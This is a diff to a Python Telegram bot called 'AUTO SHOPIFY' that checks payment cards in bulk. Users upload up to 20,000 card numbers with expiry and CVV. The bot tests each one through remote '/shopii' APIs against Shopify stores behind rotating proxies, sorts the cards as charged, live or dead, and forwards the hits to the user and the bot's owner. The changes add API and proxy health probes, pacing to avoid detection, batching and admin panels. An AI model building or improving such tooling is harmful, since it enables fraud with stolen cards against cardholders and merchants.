@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
-AUTO SHOPIFY v4 — owner-managed global sites & proxies.
-Users just /chk.
+AUTO SHOPIFY v5 — async PTB, paced concurrency, batched live feed, admin panels.
+Pre-checks all APIs + proxies before every /chk. Batches hits. Dedupes cards.
 """
 import asyncio
 import io
@@ -31,10 +31,17 @@ DEV_NAME = os.environ.get("DEV_NAME", "ZYELEO")
 OWNER_LINK = os.environ.get("OWNER_LINK", "https://t.me/zyeleo")
 DB_PATH = os.environ.get("DB_PATH", "gateway.db")
 
-BATCH_CONCURRENCY = int(os.environ.get("BATCH_CONCURRENCY", "12"))
-REQ_TIMEOUT = float(os.environ.get("REQ_TIMEOUT", "90"))
-PROXY_PROBE_TIMEOUT = 6.0
-RATE_SEC = 1.5
+# ── paced tuning ──
+BATCH_CONCURRENCY = int(os.environ.get("BATCH_CONCURRENCY", "6"))
+GLOBAL_API_SEM = int(os.environ.get("GLOBAL_API_SEM", "8"))
+REQ_TIMEOUT = float(os.environ.get("REQ_TIMEOUT", "60"))
+PROXY_PROBE_TIMEOUT = 8.0
+API_PROBE_TIMEOUT = 10.0
+RATE_SEC = 3.0
+API_COOLDOWN = 0.3
+LIVE_FEED_BATCH = 5
+LIVE_FEED_INTERVAL = 3.0
+HIT_SEND_DELAY = 0.6
 
 IST = timezone(timedelta(hours=5, minutes=30))
 
@@ -60,42 +67,66 @@ APIS = [
     "https://shpiapi4.onrender.com", "https://shpiapi3.onrender.com",
 ]
 
-_pool = deque(APIS)
-_pool_lock = asyncio.Lock()
 _client: Optional[httpx.AsyncClient] = None
+_global_sem = asyncio.Semaphore(GLOBAL_API_SEM)
 
 
 def _client_get() -> httpx.AsyncClient:
     global _client
     if _client is None or _client.is_closed:
         _client = httpx.AsyncClient(
-            timeout=httpx.Timeout(REQ_TIMEOUT, connect=10.0),
-            limits=httpx.Limits(max_connections=300, max_keepalive_connections=150),
+            timeout=httpx.Timeout(REQ_TIMEOUT, connect=15.0),
+            limits=httpx.Limits(max_connections=120, max_keepalive_connections=60),
         )
     return _client
 
 
-async def _pick() -> str:
-    async with _pool_lock:
-        api = _pool[0]
-        _pool.rotate(-1)
-        return api
+# ─────────────── API + proxy health probes ───────────────
+async def _api_alive(api_url: str, timeout=API_PROBE_TIMEOUT) -> bool:
+    c = _client_get()
+    base = api_url.rstrip("/")
+    try:
+        r = await c.get(base + "/", timeout=timeout)
+        if r.status_code in (200, 400, 404, 405):
+            return True
+    except Exception:
+        pass
+    try:
+        r = await c.post(base + "/shopii",
+                         json={"cc": "0|0|0|0", "site": "test.com"},
+                         timeout=timeout)
+        if r.status_code in (200, 400, 422):
+            return True
+    except Exception:
+        pass
+    return False
 
 
-async def _call(path: str, payload: dict) -> dict:
-    for _ in range(len(APIS)):
-        api = await _pick()
-        try:
-            c = _client_get()
-            r = await c.post(f"{api}{path}", json=payload)
-            if r.status_code in (200, 400):
-                try:
-                    return r.json()
-                except Exception:
-                    return {"Response": "ERROR", "error": "bad-json"}
-        except Exception:
-            continue
-    return {"Response": "ERROR", "error": "all hosts failed"}
+async def _proxy_alive(proxy, timeout=PROXY_PROBE_TIMEOUT) -> bool:
+    try:
+        c = _client_get()
+        r = await c.get("https://api.ipify.org?format=json", proxy=proxy, timeout=timeout)
+        return r.status_code == 200
+    except Exception:
+        return False
+
+
+async def probe_apis() -> tuple[list[str], list[str]]:
+    results = await asyncio.gather(*[_api_alive(a) for a in APIS])
+    live = [a for a, ok in zip(APIS, results) if ok]
+    dead = [a for a, ok in zip(APIS, results) if not ok]
+    return live, dead
+
+
+async def probe_proxies(proxies: list[str]) -> tuple[list[str], list[str]]:
+    if not proxies:
+        return [], []
+    async def probe(p):
+        return (p, await _proxy_alive(p))
+    res = await asyncio.gather(*[probe(p) for p in proxies])
+    live = [p for p, ok in res if ok]
+    dead = [p for p, ok in res if not ok]
+    return live, dead
 
 
 # ─────────────── DB ───────────────
@@ -370,19 +401,14 @@ def _site_norm(s):
     return s.rstrip("/")
 
 
-async def _proxy_alive(proxy, timeout=PROXY_PROBE_TIMEOUT):
-    try:
-        c = _client_get()
-        r = await c.get("https://api.ipify.org?format=json", proxy=proxy, timeout=timeout)
-        return r.status_code == 200
-    except Exception:
-        return False
-
-
+_BIN_CACHE = {}
 def _bin_info(cc):
     num = re.sub(r"\D", "", cc.split("|")[0])
     if not num:
         return "UNKNOWN"
+    key = num[:6]
+    if key in _BIN_CACHE:
+        return _BIN_CACHE[key]
     if num[0] == "4":
         brand = "VISA"
     elif num[:2] in ("51","52","53","54","55") or (len(num) >= 4 and 2221 <= int(num[:4]) <= 2720):
@@ -395,7 +421,62 @@ def _bin_info(cc):
         brand = "JCB"
     else:
         brand = "UNKNOWN"
-    return f"{brand} - {num[:6]}"
+    info = f"{brand} - {num[:6]}"
+    _BIN_CACHE[key] = info
+    return info
+
+
+# ─────────────── live feed batcher ───────────────
+class LiveFeed:
+    def __init__(self, bot, chat_id, owner_id=None, interval=LIVE_FEED_INTERVAL, batch=LIVE_FEED_BATCH):
+        self.bot = bot
+        self.chat_id = chat_id
+        self.owner_id = owner_id
+        self.interval = interval
+        self.batch = batch
+        self.buffer = []
+        self.lock = asyncio.Lock()
+        self._task = None
+        self._stop = False
+
+    def start(self):
+        self._task = asyncio.create_task(self._run())
+
+    async def add(self, text):
+        async with self.lock:
+            self.buffer.append(text)
+            full = len(self.buffer) >= self.batch
+        if full:
+            await self._flush()
+
+    async def _flush(self):
+        async with self.lock:
+            if not self.buffer:
+                return
+            items = self.buffer
+            self.buffer = []
+        for t in items:
+            try:
+                await self.bot.send_message(self.chat_id, t, parse_mode=ParseMode.MARKDOWN)
+            except Exception:
+                pass
+            if self.owner_id and self.owner_id != self.chat_id:
+                try:
+                    await self.bot.send_message(self.owner_id, t, parse_mode=ParseMode.MARKDOWN)
+                except Exception:
+                    pass
+            await asyncio.sleep(HIT_SEND_DELAY)
+
+    async def _run(self):
+        while not self._stop:
+            await asyncio.sleep(self.interval)
+            await self._flush()
+
+    async def stop(self):
+        self._stop = True
+        if self._task:
+            self._task.cancel()
+        await self._flush()
 
 
 # ─────────────── messages ───────────────
@@ -445,20 +526,6 @@ def _results_msg(stats, gateway, price, cur, elapsed_s, charged_ccs, live_ccs):
     )
 
 
-# ─────────────── core ───────────────
-async def _check_one(card, sites, proxies):
-    for site in sites:
-        payload = {"cc": card, "site": site, "min_price": 0.5, "max_price": 0.0}
-        if proxies:
-            payload["proxy_urls"] = ",".join(proxies)
-            payload["proxy"] = proxies[0]
-        row = await _call("/shopii", payload)
-        if row.get("Response") != "ERROR":
-            row["_site"] = site
-            return row
-    return {"Response": "ERROR", "CC": card, "error": "all sites failed"}
-
-
 # ─────────────── /chk ───────────────
 async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
@@ -470,7 +537,7 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if running.get(uid):
         return await update.message.reply_text("already running. /stop first")
     if not _rate_ok(uid):
-        return await update.message.reply_text("⏳ slow down")
+        return await update.message.reply_text(f"⏳ slow down — wait {int(RATE_SEC)}s")
 
     cards = []
     if update.message.reply_to_message:
@@ -492,7 +559,13 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             "usage:\n• `/chk cc|mm|yy|cvv`\n• reply to `.txt` with `/chk`",
             parse_mode=ParseMode.MARKDOWN)
 
-    valid = [n for n in (_normalize_card(c) for c in cards) if n]
+    seen = set()
+    valid = []
+    for c in cards:
+        n = _normalize_card(c)
+        if n and n not in seen:
+            seen.add(n)
+            valid.append(n)
     if not valid:
         return await update.message.reply_text("❌ no valid cards")
     if len(valid) > 20000:
@@ -502,21 +575,40 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not sites:
         return await update.message.reply_text("⚠️ owner hasn't added sites yet. try later.")
 
-    proxies = await g_proxies()
-    live_proxies = proxies
-    if proxies:
-        probe_msg = await update.message.reply_text(f"🔍 probing {len(proxies)} proxies…")
-        async def probe(p):
-            return (p, await _proxy_alive(p))
-        res = await asyncio.gather(*[probe(p) for p in proxies])
-        live_proxies = [p for p, ok in res if ok]
-        dead = len(res) - len(live_proxies)
+    # ── PRE-CHECK: probe ALL APIs ──
+    status = await update.message.reply_text(
+        f"🔍 probing `{len(APIS)}` APIs before check…", parse_mode=ParseMode.MARKDOWN)
+    live_apis, dead_apis = await probe_apis()
+    try:
+        await status.edit_text(
+            f"⚙️ *API Health*\n✅ live: `{len(live_apis)}` · ❌ dead: `{len(dead_apis)}`",
+            parse_mode=ParseMode.MARKDOWN)
+    except Exception:
+        pass
+    if not live_apis:
+        return await status.edit_text("❌ all APIs dead. try later.")
+
+    # ── PRE-CHECK: probe ALL proxies ──
+    all_proxies = await g_proxies()
+    live_proxies = []
+    if all_proxies:
+        pstatus = await update.message.reply_text(
+            f"🔍 probing `{len(all_proxies)}` proxies…", parse_mode=ParseMode.MARKDOWN)
+        live_proxies, dead_proxies = await probe_proxies(all_proxies)
         try:
-            await probe_msg.edit_text(f"✅ live `{len(live_proxies)}` · ❌ dead `{dead}`", parse_mode=ParseMode.MARKDOWN)
+            await pstatus.edit_text(
+                f"🌐 *Proxy Health*\n✅ live: `{len(live_proxies)}` · ❌ dead: `{len(dead_proxies)}`\n"
+                f"⚙️ using `{len(live_apis)}` live APIs",
+                parse_mode=ParseMode.MARKDOWN)
         except Exception:
             pass
         if not live_proxies:
-            live_proxies = []
+            try:
+                await pstatus.edit_text(
+                    "⚠️ all proxies dead — running WITHOUT proxy",
+                    parse_mode=ParseMode.MARKDOWN)
+            except Exception:
+                pass
 
     running[uid] = True
     mention = f"@{update.effective_user.username}" if update.effective_user.username else update.effective_user.first_name
@@ -528,6 +620,59 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     lock = asyncio.Lock()
     meta = {"gateway": "Shopify Payments", "price": "?", "cur": "USD"}
 
+    # live API pool only
+    live_pool = deque(live_apis)
+    live_pool_lock = asyncio.Lock()
+    api_last = {a: 0.0 for a in live_apis}
+
+    async def pick_live() -> str:
+        async with live_pool_lock:
+            api = live_pool[0]
+            live_pool.rotate(-1)
+            return api
+
+    async def call_live(path: str, payload: dict) -> dict:
+        async with _global_sem:
+            for _ in range(min(len(live_apis), 5)):
+                api = await pick_live()
+                now = time.time()
+                gap = API_COOLDOWN - (now - api_last.get(api, 0))
+                if gap > 0:
+                    await asyncio.sleep(gap)
+                api_last[api] = time.time()
+                try:
+                    c = _client_get()
+                    r = await c.post(f"{api}{path}", json=payload)
+                    if r.status_code in (200, 400):
+                        try:
+                            return r.json()
+                        except Exception:
+                            return {"Response": "ERROR", "error": "bad-json"}
+                except Exception:
+                    continue
+            return {"Response": "ERROR", "error": "all live hosts failed"}
+
+    async def check_one(card):
+        for site in sites:
+            payload = {"cc": card, "site": site, "min_price": 0.5, "max_price": 0.0}
+            if live_proxies:
+                payload["proxy_urls"] = ",".join(live_proxies)
+                payload["proxy"] = live_proxies[0]
+            row = await call_live("/shopii", payload)
+            if row.get("Response") != "ERROR":
+                row["_site"] = site
+                return row
+        return {"Response": "ERROR", "CC": card, "error": "all sites failed"}
+
+    feed = LiveFeed(
+        ctx.bot,
+        update.effective_chat.id,
+        OWNER_ID if OWNER_ID != uid else None,
+        interval=LIVE_FEED_INTERVAL,
+        batch=LIVE_FEED_BATCH,
+    )
+    feed.start()
+
     async def run_one(card):
         if not running.get(uid):
             return
@@ -535,7 +680,7 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             if not running.get(uid):
                 return
             try:
-                row = await _check_one(card, sites, live_proxies)
+                row = await check_one(card)
             except Exception as e:
                 row = {"Response": "ERROR", "CC": card, "error": str(e)[:80]}
             kind = _classify(row)
@@ -568,24 +713,19 @@ async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             if kind in ("charged", "live"):
                 await db_hit_save(uid, row.get("_site", sites[0]), row)
                 txt = _hit_msg(row, uid, mention, kind)
-                try:
-                    await ctx.bot.send_message(update.effective_chat.id, txt, parse_mode=ParseMode.MARKDOWN)
-                except Exception:
-                    pass
-                if OWNER_ID and OWNER_ID != uid:
-                    try:
-                        await ctx.bot.send_message(OWNER_ID, txt, parse_mode=ParseMode.MARKDOWN)
-                    except Exception:
-                        pass
+                await feed.add(txt)
 
     await asyncio.gather(*[run_one(c) for c in valid])
     running[uid] = False
+    await feed.stop()
 
     elapsed = int(time.time() - t0)
     file_buf = io.BytesIO()
     header = (
         f"# AUTO SHOPIFY — {datetime.now(IST).strftime('%Y-%m-%d %H:%M:%S IST')}\n"
         f"# User: {mention} (id={uid})\n"
+        f"# APIs used: {len(live_apis)} live / {len(dead_apis)} dead\n"
+        f"# Proxies used: {len(live_proxies)} live\n"
         f"# Total: {counters['checked']} | Charged: {counters['charged']} | "
         f"Live: {counters['live']} | Dead: {counters['dead']} | "
         f"Error: {counters['errors']} | API Error: {counters['api_errors']}\n"
@@ -776,11 +916,7 @@ async def cmd_addpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not valid_raw:
         return await update.message.reply_text(f"❌ no valid proxies (bad `{bad}`)", parse_mode=ParseMode.MARKDOWN)
     await update.message.reply_text(f"🔍 probing `{len(valid_raw)}` proxies…", parse_mode=ParseMode.MARKDOWN)
-    async def probe(p):
-        return (p, await _proxy_alive(p))
-    res = await asyncio.gather(*[probe(p) for p in valid_raw])
-    live = [p for p, ok in res if ok]
-    dead = len(res) - len(live)
+    live, dead = await probe_proxies(valid_raw)
     added = dup = 0
     for p in live:
         if await g_proxy_add(p):
@@ -790,7 +926,7 @@ async def cmd_addpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     total = await g_proxies()
     await update.message.reply_text(
         f"📊 *Proxy add result*\n\n"
-        f"✅ live `{len(live)}` · ❌ dead `{dead}` · ➖ bad `{bad}`\n"
+        f"✅ live `{len(live)}` · ❌ dead `{len(dead)}` · ➖ bad `{bad}`\n"
         f"📥 added `{added}` · dup `{dup}`\n"
         f"🌐 global proxies: `{len(total)}`",
         parse_mode=ParseMode.MARKDOWN)
@@ -813,34 +949,58 @@ async def cmd_clearpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
 
 @_owner_only
+async def cmd_health(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    msg = await update.message.reply_text(f"🔍 probing `{len(APIS)}` APIs…", parse_mode=ParseMode.MARKDOWN)
+    live_apis, dead_apis = await probe_apis()
+    proxies = await g_proxies()
+    live_proxies, dead_proxies = await probe_proxies(proxies) if proxies else ([], [])
+    lines = [
+        f"🏥 *Health Check*",
+        f"",
+        f"⚙️ *APIs:* ✅ `{len(live_apis)}` · ❌ `{len(dead_apis)}`",
+    ]
+    if dead_apis:
+        lines.append("\n*Dead APIs:*")
+        for a in dead_apis[:10]:
+            lines.append(f"• `{a}`")
+        if len(dead_apis) > 10:
+            lines.append(f"… +`{len(dead_apis)-10}` more")
+    lines.append(f"\n🌐 *Proxies:* ✅ `{len(live_proxies)}` · ❌ `{len(dead_proxies)}`")
+    try:
+        await msg.edit_text("\n".join(lines), parse_mode=ParseMode.MARKDOWN)
+    except Exception:
+        await update.message.reply_text("\n".join(lines), parse_mode=ParseMode.MARKDOWN)
+
+
+@_owner_only
 async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     nsites = len(await g_sites())
     nproxies = len(await g_proxies())
     text = (
-        f"👑 *Admin*\n\n"
-        f"🌐 global sites: `{nsites}`\n"
-        f"🌐 global proxies: `{nproxies}`\n\n"
-        f"*Sites:*\n"
-        f"`/addsites domain.com` or reply .txt\n"
-        f"`/mysites` `/clearsites`\n\n"
-        f"*Proxies:*\n"
-        f"`/addpxy host:port` or reply .txt\n"
-        f"`/myproxy` `/clearpxy`\n\n"
-        f"*Users:*\n"
-        f"`/genkey premium <days> <qty> <max_dev>`\n"
-        f"`/giveplan <uid> <days>`\n"
-        f"`/userinfo <uid>`\n"
-        f"`/revoke KEY`\n"
-        f"`/broadcast <text>`\n"
+        f"👑 *Admin Panel*\n\n"
+        f"🌐 sites: `{nsites}`\n"
+        f"🌐 proxies: `{nproxies}`\n"
+        f"⚙️ APIs: `{len(APIS)}`\n\n"
+        f"Tap below 👇"
     )
-    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN)
+    kb = InlineKeyboardMarkup([
+        [InlineKeyboardButton("🌐 Sites", callback_data="adm_sites"),
+         InlineKeyboardButton("🌐 Proxies", callback_data="adm_proxies")],
+        [InlineKeyboardButton("🏥 Health", callback_data="adm_health"),
+         InlineKeyboardButton("📊 Active Jobs", callback_data="adm_monitor")],
+        [InlineKeyboardButton("🔑 Gen Keys", callback_data="adm_genkey_hint"),
+         InlineKeyboardButton("📢 Broadcast", callback_data="adm_broadcast_hint")],
+        [InlineKeyboardButton("👤 User Info", callback_data="adm_userinfo_hint"),
+         InlineKeyboardButton("🎁 Give Plan", callback_data="adm_giveplan_hint")],
+    ])
+    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
 
 
 @_owner_only
 async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if len(ctx.args) < 4:
         return await update.message.reply_text(
-            "usage: `/genkey premium 50 5 1`", parse_mode=ParseMode.MARKDOWN)
+            "usage: `/genkey premium <days> <qty> <max_dev>`", parse_mode=ParseMode.MARKDOWN)
     try:
         plan, days, qty, max_dev = ctx.args[0].lower(), int(ctx.args[1]), int(ctx.args[2]), int(ctx.args[3])
     except ValueError:
@@ -860,9 +1020,9 @@ async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         f"📊 *Quantity:* {qty}\n"
         f"━━━━━━━━━━━━━━━━━\n{key_lines}\n━━━━━━━━━━━━━━━━━\n"
         f"💡 *Redeem:* `/redeem KEY`\n"
-        f"🤖 *Bot:* @{BOT_USERNAME}\n\n"
+        f"🤖 *Bot:* {BOT_USERNAME}\n\n"
         f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"🤖 Bot: @{BOT_USERNAME}\n"
+        f"🤖 Bot: {BOT_USERNAME}\n"
         f"👑 Admin: [Click here]({OWNER_LINK})\n"
         f"━━━━━━━━━━━━━━━━━━━━━━━━━━"
     )
@@ -936,23 +1096,118 @@ async def cmd_revoke(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text("✅ revoked")
 
 
+@_owner_only
+async def cmd_monitor(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    active = [u for u, r in running.items() if r]
+    if not active:
+        return await update.message.reply_text("📊 no active jobs")
+    body = "\n".join(f"• `{u}` — running" for u in active)
+    await update.message.reply_text(f"📊 *Active ({len(active)}):*\n{body}", parse_mode=ParseMode.MARKDOWN)
+
+
+# ─────────────── callbacks ───────────────
 async def on_callback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     await q.answer()
-    if q.data == "buy":
-        await q.message.reply_text(f"💎 Contact owner: {OWNER_LINK}", disable_web_page_preview=True)
-    elif q.data == "stats":
+    d = q.data
+
+    # public
+    if d == "buy":
+        return await q.message.reply_text(f"💎 Contact owner: {OWNER_LINK}", disable_web_page_preview=True)
+    if d == "stats":
         s = await db_stats_get(q.from_user.id)
-        await q.message.reply_text(
+        return await q.message.reply_text(
             f"Checked `{s['checked']}` · Charged `{s['charged']}` · Live `{s['live']}` · Dead `{s['dead']}`",
             parse_mode=ParseMode.MARKDOWN)
+
+    # admin-only below
+    if not _is_owner(q.from_user.id):
+        return
+
+    if d == "adm_sites":
+        lst = await g_sites()
+        body = "\n".join(f"`{i+1}.` `{s}`" for i, s in enumerate(lst[:50])) or "—"
+        kb = InlineKeyboardMarkup([[
+            InlineKeyboardButton("➕ Add", callback_data="adm_addsites_hint"),
+            InlineKeyboardButton("🗑 Clear", callback_data="adm_clearsites"),
+            InlineKeyboardButton("🔙", callback_data="adm_back"),
+        ]])
+        await q.message.reply_text(f"🌐 *Sites ({len(lst)}):*\n{body}", parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
+    elif d == "adm_addsites_hint":
+        await q.message.reply_text("`/addsites domain.com` or reply .txt with /addsites", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_clearsites":
+        await g_sites_clear()
+        await q.message.reply_text("🗑 sites cleared")
+    elif d == "adm_proxies":
+        lst = await g_proxies()
+        body = "\n".join(f"`{i+1}.` `{p}`" for i, p in enumerate(lst[:50])) or "—"
+        kb = InlineKeyboardMarkup([[
+            InlineKeyboardButton("➕ Add", callback_data="adm_addpxy_hint"),
+            InlineKeyboardButton("🗑 Clear", callback_data="adm_clearpxy"),
+            InlineKeyboardButton("🔙", callback_data="adm_back"),
+        ]])
+        await q.message.reply_text(f"🌐 *Proxies ({len(lst)}):*\n{body}", parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
+    elif d == "adm_addpxy_hint":
+        await q.message.reply_text("`/addpxy host:port` or reply .txt with /addpxy", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_clearpxy":
+        await g_proxies_clear()
+        await q.message.reply_text("🗑 proxies cleared")
+    elif d == "adm_health":
+        live_apis, dead_apis = await probe_apis()
+        proxies = await g_proxies()
+        live_proxies, dead_proxies = await probe_proxies(proxies) if proxies else ([], [])
+        await q.message.reply_text(
+            f"🏥 *Health*\n"
+            f"⚙️ APIs: ✅ `{len(live_apis)}` · ❌ `{len(dead_apis)}`\n"
+            f"🌐 Proxies: ✅ `{len(live_proxies)}` · ❌ `{len(dead_proxies)}`",
+            parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_monitor":
+        active = [u for u, r in running.items() if r]
+        if not active:
+            await q.message.reply_text("📊 no active jobs")
+        else:
+            body = "\n".join(f"• `{u}` — running" for u in active)
+            await q.message.reply_text(f"📊 *Active ({len(active)}):*\n{body}", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_genkey_hint":
+        await q.message.reply_text("`/genkey premium <days> <qty> <max_dev>`", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_broadcast_hint":
+        await q.message.reply_text("`/broadcast <text>`", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_userinfo_hint":
+        await q.message.reply_text("`/userinfo <uid>`", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_giveplan_hint":
+        await q.message.reply_text("`/giveplan <uid> <days>`", parse_mode=ParseMode.MARKDOWN)
+    elif d == "adm_back":
+        await cmd_admin_from_cb(q)
+
+
+async def cmd_admin_from_cb(q):
+    nsites = len(await g_sites())
+    nproxies = len(await g_proxies())
+    text = (
+        f"👑 *Admin Panel*\n\n"
+        f"🌐 sites: `{nsites}`\n"
+        f"🌐 proxies: `{nproxies}`\n"
+        f"⚙️ APIs: `{len(APIS)}`\n\n"
+        f"Tap below 👇"
+    )
+    kb = InlineKeyboardMarkup([
+        [InlineKeyboardButton("🌐 Sites", callback_data="adm_sites"),
+         InlineKeyboardButton("🌐 Proxies", callback_data="adm_proxies")],
+        [InlineKeyboardButton("🏥 Health", callback_data="adm_health"),
+         InlineKeyboardButton("📊 Active Jobs", callback_data="adm_monitor")],
+        [InlineKeyboardButton("🔑 Gen Keys", callback_data="adm_genkey_hint"),
+         InlineKeyboardButton("📢 Broadcast", callback_data="adm_broadcast_hint")],
+        [InlineKeyboardButton("👤 User Info", callback_data="adm_userinfo_hint"),
+         InlineKeyboardButton("🎁 Give Plan", callback_data="adm_giveplan_hint")],
+    ])
+    await q.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
 
 
 # ─────────────── boot ───────────────
 async def _on_startup(app):
     await db_init()
     _client_get()
-    print(f"{BOT_NAME} v4 up · {len(APIS)} APIs · x{BATCH_CONCURRENCY} parallel")
+    print(f"{BOT_NAME} v5 up · {len(APIS)} APIs · x{BATCH_CONCURRENCY} parallel · paced")
 
 
 async def _on_shutdown(app):
@@ -975,7 +1230,7 @@ def main():
         ("start", cmd_start),
         ("chk", cmd_chk), ("stop", cmd_stop),
         ("stats", cmd_stats), ("redeem", cmd_redeem), ("buy", cmd_buy),
-        ("admin", cmd_admin),
+        ("admin", cmd_admin), ("monitor", cmd_monitor), ("health", cmd_health),
         ("addsites", cmd_addsites), ("mysites", cmd_mysites), ("clearsites", cmd_clearsites),
         ("addpxy", cmd_addpxy), ("myproxy", cmd_myproxy), ("clearpxy", cmd_clearpxy),
         ("genkey", cmd_genkey), ("broadcast", cmd_broadcast),
